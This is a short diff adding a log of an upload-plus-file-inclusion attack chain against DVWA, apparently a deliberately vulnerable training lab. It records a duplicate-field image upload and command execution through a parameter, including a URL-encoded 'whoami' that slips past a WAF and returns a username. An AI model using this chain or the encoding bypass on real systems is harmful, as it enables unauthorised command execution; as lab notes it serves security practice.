@@ -1,0 +1,6 @@
+# DVWA upload + FI chain
+
+upload duplicate-field chainvexhy.jpg HTTP 200 OK
+include c=who%61mi       HTTP 200 himobrine\lenovo
+include c=echo%20HELLO   HTTP 403 WAF-BLOCKED
+include c=whoami         HTTP 403 WAF-BLOCKED
